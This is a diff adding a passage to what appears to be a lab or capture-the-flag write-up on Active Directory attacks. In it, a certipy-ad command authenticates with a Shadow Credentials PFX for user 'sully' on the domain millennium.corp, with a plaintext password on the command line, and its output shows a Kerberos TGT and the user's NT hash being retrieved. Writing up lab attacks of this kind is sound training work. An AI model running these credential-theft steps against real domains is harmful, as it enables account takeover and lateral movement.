@@ -190,5 +190,22 @@ This tool can add ShadowCredentials, this will be perfect if the domain supports
 I now have a PFX i can auth with
 
 ```python
+❯❯❯ certipy-ad auth -pfx iogTUvMz.pfx -dc-ip 10.1.224.2 -username sully -password 'NwunSv1TRhDsHWyq9ccv' -domain millennium.corp
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
 
+/usr/lib/python3/dist-packages/certipy/lib/certificate.py:662: CryptographyDeprecationWarning: Parsed a serial number which wasn't positive (i.e., it was negative or zero), which is disallowed by RFC 5280. Loading this certificate will cause an exception in a future release of cryptography.
+  return pkcs12.load_key_and_certificates(pfx, password)[:-1]
+[*] Certificate identities:
+[*]     No identities found in this certificate
+[!] Could not find identity in the provided certificate
+[*] Using principal: 'sully@millennium.corp'
+[*] Trying to get TGT...
+[*] Got TGT
+[*] Saving credential cache to 'sully.ccache'
+[*] Wrote credential cache to 'sully.ccache'
+[*] Trying to retrieve NT hash for 'sully'
+[*] Got hash for 'sully@millennium.corp': aad3b435b51404eeaad3b435b51404ee:7824282ac1df535de6726dac2b68556e
 ```
+
+I now have the NT hash for this user
+
